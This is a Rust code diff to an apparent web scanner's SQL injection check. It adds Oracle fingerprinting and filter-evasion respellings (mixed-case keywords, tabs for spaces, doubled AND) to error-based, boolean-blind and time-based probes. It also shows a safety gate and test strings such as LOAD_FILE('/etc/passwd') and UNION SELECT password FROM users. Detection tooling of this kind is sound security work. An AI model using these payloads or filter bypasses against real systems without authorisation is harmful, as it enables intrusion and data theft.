@@ -39,9 +39,16 @@ enum Dbms {
     Postgres,
     Mssql,
     Sqlite,
+    Oracle,
 }
 
-const ALL: [Dbms; 4] = [Dbms::MySql, Dbms::Postgres, Dbms::Mssql, Dbms::Sqlite];
+const ALL: [Dbms; 5] = [
+    Dbms::MySql,
+    Dbms::Postgres,
+    Dbms::Mssql,
+    Dbms::Sqlite,
+    Dbms::Oracle,
+];
 
 impl Dbms {
     fn name(self) -> &'static str {
@@ -50,6 +57,7 @@ impl Dbms {
             Self::Postgres => "PostgreSQL",
             Self::Mssql => "Microsoft SQL Server",
             Self::Sqlite => "SQLite",
+            Self::Oracle => "Oracle Database",
         }
     }
 
@@ -59,6 +67,9 @@ impl Dbms {
             Self::MySql | Self::Postgres => "VERSION()",
             Self::Mssql => "@@VERSION",
             Self::Sqlite => "SQLITE_VERSION()",
+            // Oracle has no version function: this one read of the banner is the single `FROM` besides the
+            // PostgreSQL sleep that [`safe`] allows.
+            Self::Oracle => ORACLE_BANNER,
         }
     }
 
@@ -67,6 +78,7 @@ impl Dbms {
             Self::MySql => Some("DATABASE()"),
             Self::Postgres => Some("CURRENT_DATABASE()"),
             Self::Mssql => Some("DB_NAME()"),
+            Self::Oracle => Some("SYS_CONTEXT('USERENV','DB_NAME')"),
             Self::Sqlite => None,
         }
     }
@@ -76,6 +88,7 @@ impl Dbms {
             Self::MySql => Some("CURRENT_USER()"),
             Self::Postgres => Some("CURRENT_USER"),
             Self::Mssql => Some("SYSTEM_USER"),
+            Self::Oracle => Some("USER"),
             Self::Sqlite => None,
         }
     }
@@ -87,6 +100,7 @@ impl Dbms {
             Self::Postgres => "PG_BACKEND_PID()>0",
             Self::Mssql => "@@SPID>0",
             Self::Sqlite => "LENGTH(SQLITE_VERSION())>0",
+            Self::Oracle => "ROWNUM>0",
         }
     }
 
@@ -97,7 +111,7 @@ impl Dbms {
             Self::MySql => Some(format!("EXTRACTVALUE(1,CONCAT(0x7e,({expr})))")),
             Self::Postgres => Some(format!("1=CAST(('{marker}'||({expr})) AS INT)")),
             Self::Mssql => Some(format!("1=CONVERT(INT,('{marker}'+({expr})))")),
-            Self::Sqlite => None,
+            Self::Sqlite | Self::Oracle => None,
         }
     }
 
@@ -105,7 +119,7 @@ impl Dbms {
     fn char_code(self, expr: &str, pos: usize) -> String {
         match self {
             Self::MySql | Self::Mssql => format!("ASCII(SUBSTRING(({expr}),{pos},1))"),
-            Self::Postgres => format!("ASCII(SUBSTR(({expr}),{pos},1))"),
+            Self::Postgres | Self::Oracle => format!("ASCII(SUBSTR(({expr}),{pos},1))"),
             Self::Sqlite => format!("UNICODE(SUBSTR(({expr}),{pos},1))"),
         }
     }
@@ -115,25 +129,104 @@ impl Dbms {
         match self {
             Self::MySql => Some(format!("SLEEP({secs})")),
             Self::Postgres => Some(format!("1=(SELECT 1 FROM PG_SLEEP({secs}))")),
-            Self::Mssql | Self::Sqlite => None,
+            Self::Mssql | Self::Sqlite | Self::Oracle => None,
         }
     }
 }
 
+/// Oracle's version banner: the one system view this check reads, one row.
+const ORACLE_BANNER: &str = "SELECT BANNER FROM V$VERSION WHERE ROWNUM=1";
+
+/// How the probes are spelled to get past a filter that matches the plain form. A transform changes spelling only:
+/// the statement means the same, so it stays inside what [`safe`] checks (which looks at the plain meaning:
+/// case-folded, whitespace folded to spaces). Text inside quotes is never changed.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
-enum Ctx {
-    /// The value is a number in the query: `WHERE id = 1 AND ...`.
-    Numeric,
-    /// The value sits in quotes: `WHERE id = '1' AND ...`.
-    Quoted,
+enum Tamper {
+    /// As written.
+    Plain,
+    /// `AnD`, `sElEcT`: a filter that matches `AND` or `and` only.
+    MixedCase,
+    /// A tab for every space: a filter that looks for spaces.
+    Tab,
+    /// `ANANDD`: a filter that strips `AND` once.
+    Doubled,
+}
+
+impl Tamper {
+    const FILTER_BYPASSES: [Tamper; 3] = [Tamper::MixedCase, Tamper::Tab, Tamper::Doubled];
+
+    fn name(self) -> &'static str {
+        match self {
+            Self::Plain => "plain",
+            Self::MixedCase => "mixed-case keywords",
+            Self::Tab => "tabs for spaces",
+            Self::Doubled => "doubled AND",
+        }
+    }
+
+    fn apply(self, s: &str) -> String {
+        if self == Self::Plain {
+            return s.to_string();
+        }
+        let mut out = String::with_capacity(s.len() + 8);
+        let (mut quoted, mut word) = (false, String::new());
+        let flush = |w: &mut String, out: &mut String| {
+            // A word that starts with a digit (`0x7e`, `1e5`) is a number: left alone.
+            let numeric = w.chars().next().is_some_and(|c| c.is_ascii_digit());
+            match self {
+                Self::MixedCase if !numeric => {
+                    out.extend(w.chars().enumerate().map(|(i, c)| {
+                        if i % 2 == 0 {
+                            c.to_ascii_uppercase()
+                        } else {
+                            c.to_ascii_lowercase()
+                        }
+                    }));
+                }
+                Self::Doubled if w.eq_ignore_ascii_case("and") => out.push_str("ANANDD"),
+                _ => out.push_str(w),
+            }
+            w.clear();
+        };
+        for c in s.chars() {
+            if quoted {
+                out.push(c);
+                quoted = c != '\'';
+            } else if c == '\'' {
+                flush(&mut word, &mut out);
+                out.push(c);
+                quoted = true;
+            } else if c.is_ascii_alphanumeric() || matches!(c, '_' | '$' | '@') {
+                word.push(c);
+            } else {
+                flush(&mut word, &mut out);
+                out.push(if c == ' ' && self == Self::Tab { '\t' } else { c });
+            }
+        }
+        flush(&mut word, &mut out);
+        out
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+struct Ctx {
+    /// The value sits in quotes in the query (`WHERE id = '1' AND ...`), otherwise it is a number (`WHERE id = 1 AND ...`).
+    quoted: bool,
+    tamper: Tamper,
 }
 
 impl Ctx {
+    const fn new(quoted: bool, tamper: Tamper) -> Self {
+        Self { quoted, tamper }
+    }
+
     /// `orig` with the condition `cond` added, so that the rest of the query stays valid. No comment, no `;`.
     fn wrap(self, orig: &str, cond: &str) -> String {
-        match self {
-            Self::Numeric => format!("{orig} AND {cond}"),
-            Self::Quoted => format!("{orig}' AND {cond} AND '1'='1"),
+        let (and, cond) = (self.tamper.apply(" AND "), self.tamper.apply(cond));
+        if self.quoted {
+            format!("{orig}'{and}{cond}{and}'1'='1")
+        } else {
+            format!("{orig}{and}{cond}")
         }
     }
 }
@@ -146,6 +239,7 @@ struct Stop;
 /// What was proven.
 struct Fp {
     technique: &'static str,
+    tamper: Tamper,
     dbms: Option<Dbms>,
     version: Option<String>,
     database: Option<String>,
@@ -156,10 +250,10 @@ struct Fp {
 }
 
 /// Whether a payload stays inside what this check promises: no stacked statement, comment, `UNION`, write, file or
-/// command, no schema or system tables, and only the one `FROM` the PostgreSQL sleep needs. Checked on every payload
+/// command, no schema or system tables, and only the one `FROM` the PostgreSQL sleep or Oracle's version banner needs. Checked on every payload
 /// before it is sent.
 pub(crate) fn safe(payload: &str) -> bool {
-    let low = payload.to_ascii_lowercase();
+    let low = payload.to_ascii_lowercase().replace(['\t', '\n', '\r'], " ");
     const NEVER: &[&str] = &[
         ";",
         "--",
@@ -205,7 +299,8 @@ pub(crate) fn safe(payload: &str) -> bool {
         return false;
     }
     let froms = low.matches(" from ").count();
-    froms == 0 || (froms == 1 && low.contains("from pg_sleep("))
+    froms == 0
+        || (froms == 1 && (low.contains("from pg_sleep(") || low.contains("from v$version where rownum=1)")))
 }
 
 /// A confirmed target is written `host:port`.
@@ -266,6 +361,12 @@ pub(crate) async fn run(sh: &Shared, req: &Req, point: &Point) {
     {
         found.push_str(&p);
     }
+    if fp.tamper != Tamper::Plain {
+        found.push_str(&format!(
+            " A filter turned the plain probes away; the probes were respelled ({}), which changes their spelling only.",
+            fp.tamper.name()
+        ));
+    }
     found.push_str(
         " Exploitation stops here by design: no table, row, credential or file was read and no stacked or \
          destructive statement was sent.",
@@ -299,19 +400,51 @@ async fn prove(sh: &Shared, req: &Req, point: &Point) -> Result<Option<Fp>, Stop
         v if v.is_empty() => "1".to_string(),
         v => v,
     };
-    let ctxs: &[Ctx] = &[Ctx::Numeric, Ctx::Quoted];
+    if let Some(fp) = attempt(sh, req, point, &orig, Tamper::Plain).await? {
+        return Ok(Some(fp));
+    }
+    // Only when an always-true condition did not get the page of the unchanged value (a filter's refusal, or a filter
+    // that cuts the keyword out) are the probes respelled; a page that shrugs the condition off is left alone.
+    if !rejected(sh, req, point, &orig).await? {
+        return Ok(None);
+    }
+    for t in Tamper::FILTER_BYPASSES {
+        if let Some(fp) = attempt(sh, req, point, &orig, t).await? {
+            return Ok(Some(fp));
+        }
+    }
+    Ok(None)
+}
+
+/// Whether a plain always-true condition got a different status or page from the unchanged value. A page that only
+/// repeats the condition back is not a refusal.
+async fn rejected(sh: &Shared, req: &Req, point: &Point, orig: &str) -> Result<bool, Stop> {
+    let base = go(sh, req, point, orig).await?;
+    let t = go(sh, req, point, &Ctx::new(false, Tamper::Plain).wrap(orig, "1=1")).await?;
+    Ok(t.status != base.status || (!same(&base, &t) && !t.body.contains("1=1")))
+}
+
+/// The three techniques in order, spelled with `tamper`.
+async fn attempt(
+    sh: &Shared,
+    req: &Req,
+    point: &Point,
+    orig: &str,
+    tamper: Tamper,
+) -> Result<Option<Fp>, Stop> {
+    let ctxs = [Ctx::new(false, tamper), Ctx::new(true, tamper)];
     for ctx in ctxs {
-        if let Some(fp) = by_error(sh, req, point, *ctx, &orig).await? {
+        if let Some(fp) = by_error(sh, req, point, ctx, orig).await? {
             return Ok(Some(fp));
         }
     }
     for ctx in ctxs {
-        if let Some(fp) = by_boolean(sh, req, point, *ctx, &orig).await? {
+        if let Some(fp) = by_boolean(sh, req, point, ctx, orig).await? {
             return Ok(Some(fp));
         }
     }
     for ctx in ctxs {
-        if let Some(fp) = by_time(sh, req, point, *ctx, &orig).await? {
+        if let Some(fp) = by_time(sh, req, point, ctx, orig).await? {
             return Ok(Some(fp));
         }
     }
@@ -349,6 +482,7 @@ async fn by_error(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str) -
         };
         let mut fp = Fp {
             technique: "error-based",
+            tamper: ctx.tamper,
             dbms: Some(d),
             version: Some(version),
             database: None,
@@ -394,6 +528,7 @@ async fn by_boolean(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str)
     }
     let mut fp = Fp {
         technique: "boolean-blind",
+        tamper: ctx.tamper,
         dbms: None,
         version: None,
         database: None,
@@ -492,6 +627,7 @@ async fn by_time(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str) ->
         if let Some(a) = proof {
             return Ok(Some(Fp {
                 technique: "time-based",
+                tamper: ctx.tamper,
                 dbms: Some(d),
                 version: None,
                 database: None,
@@ -512,7 +648,11 @@ mod tests {
     #[test]
     fn every_payload_is_safe() {
         for d in ALL {
-            for ctx in [Ctx::Numeric, Ctx::Quoted] {
+            for ctx in [false, true].into_iter().flat_map(|q| {
+                [Tamper::Plain, Tamper::MixedCase, Tamper::Tab, Tamper::Doubled]
+                    .into_iter()
+                    .map(move |t| Ctx::new(q, t))
+            }) {
                 let mut conds = vec![d.probe().to_string(), "1=1".into(), "1=2".into()];
                 for e in [Some(d.version()), d.database(), d.user()].into_iter().flatten() {
                     conds.push(d.char_code(e, 3));
@@ -540,6 +680,12 @@ mod tests {
             "1 AND LOAD_FILE('/etc/passwd')",
             "1 AND 1=1 /* x */",
             "1 AND (SELECT 1 FROM PG_SLEEP(2)) AND (SELECT 1 FROM t)",
+            "1 AND (SELECT 1 FROM V$VERSION WHERE ROWNUM=1) AND (SELECT 1 FROM t)",
+            "1 AND (SELECT banner FROM v$version)>1",
+            // Respelled with tabs or newlines, the meaning is the same and so is the verdict.
+            "1\tUNION\tSELECT\tpassword\tFROM\tusers",
+            "1\nAND\n(SELECT\tpassword\tFROM\tusers\tLIMIT\t1)='a'",
+            "1 aNd (sElEcT 1 fRoM t)",
         ] {
             assert!(!safe(bad), "{bad}");
         }
@@ -574,5 +720,30 @@ mod tests {
             None
         );
         assert_eq!(read_error(Dbms::Mssql, "bsn1", "@@VERSION", "nothing here"), None);
+    }
+
+    #[test]
+    fn respelling_changes_the_spelling_and_nothing_else() {
+        assert_eq!(Tamper::Plain.apply("1 AND 2=2"), "1 AND 2=2");
+        assert_eq!(Tamper::MixedCase.apply(" AND LENGTH(X)>0"), " AnD LeNgTh(X)>0");
+        assert_eq!(Tamper::Tab.apply(" AND 1=1 "), "\tAND\t1=1\t");
+        assert_eq!(Tamper::Doubled.apply(" AND 1=1"), " ANANDD 1=1");
+        // Quotes and numbers are left alone, so a marker still comes back as sent and `0x7e` stays hex.
+        let c = "EXTRACTVALUE(1,CONCAT(0x7e,(VERSION())))";
+        assert_eq!(
+            Tamper::MixedCase.apply(c),
+            "ExTrAcTvAlUe(1,CoNcAt(0x7e,(VeRsIoN())))"
+        );
+        assert_eq!(
+            Tamper::MixedCase.apply("1=CAST(('bsn123'||(X)) AS INT)"),
+            "1=CaSt(('bsn123'||(X)) As InT)"
+        );
+        assert_eq!(Tamper::Tab.apply("a 'x y' b"), "a\t'x y'\tb");
+        // The wrapper respells its own AND, never the page's original value.
+        assert_eq!(
+            Ctx::new(true, Tamper::Doubled).wrap("1", "1=1"),
+            "1' ANANDD 1=1 ANANDD '1'='1"
+        );
+        assert_eq!(Ctx::new(false, Tamper::Tab).wrap("a b", "1=1"), "a b\tAND\t1=1");
     }
 }
